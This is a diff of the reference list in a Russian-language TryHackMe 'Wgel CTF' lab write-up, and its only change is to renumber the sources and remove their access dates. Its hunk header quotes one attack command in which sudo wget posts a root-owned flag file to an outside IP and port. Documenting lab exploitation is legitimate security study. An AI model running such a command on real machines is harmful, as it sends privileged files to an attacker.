@@ -331,14 +331,14 @@ sudo wget --post-file=/root/root_flag.txt http://10.113.162.74:5555
 
 ## 9 Перечень использованных источников
 
-1 TryHackMe. Wgel CTF: учебная комната платформы. URL: https://tryhackme.com/room/wgelctf (дата обращения: 28.11.2026).
-2 Nmap Reference Guide. URL: https://nmap.org/book/man.html (дата обращения: 28.11.2026).
-3 Dirsearch: Web path scanner. URL: https://github.com/maurosoria/dirsearch (дата обращения: 28.11.2026).
-4 OpenSSH Manual Pages: ssh(1). URL: https://man.openbsd.org/ssh (дата обращения: 28.11.2026).
-5 GTFOBins: wget. URL: https://gtfobins.github.io/gtfobins/wget/ (дата обращения: 28.11.2026).
-6 OWASP Top 10:2021. A05:2021 Security Misconfiguration. URL: https://owasp.org/Top10/A05_2021-Security_Misconfiguration/ (дата обращения: 28.11.2026).
-7 MITRE. CWE-538: Insertion of Sensitive Information into Externally-Accessible File or Directory. URL: https://cwe.mitre.org/data/definitions/538.html (дата обращения: 28.11.2026).
-8 MITRE. CWE-250: Execution with Unnecessary Privileges. URL: https://cwe.mitre.org/data/definitions/250.html (дата обращения: 28.11.2026).
+1. TryHackMe. Wgel CTF: учебная комната платформы. URL: https://tryhackme.com/room/wgelctf.
+2. Nmap Reference Guide. URL: https://nmap.org/book/man.html.
+3. Dirsearch: Web path scanner. URL: https://github.com/maurosoria/dirsearch.
+4. OpenSSH Manual Pages: ssh(1). URL: https://man.openbsd.org/ssh.
+5. GTFOBins: wget. URL: https://gtfobins.github.io/gtfobins/wget/.
+6. OWASP Top 10:2021. A05:2021 Security Misconfiguration. URL: https://owasp.org/Top10/A05_2021-Security_Misconfiguration/.
+7. MITRE. CWE-538: Insertion of Sensitive Information into Externally-Accessible File or Directory. URL: https://cwe.mitre.org/data/definitions/538.html.
+8. MITRE. CWE-250: Execution with Unnecessary Privileges. URL: https://cwe.mitre.org/data/definitions/250.html.
 
 ## Лист регистрации изменений
 
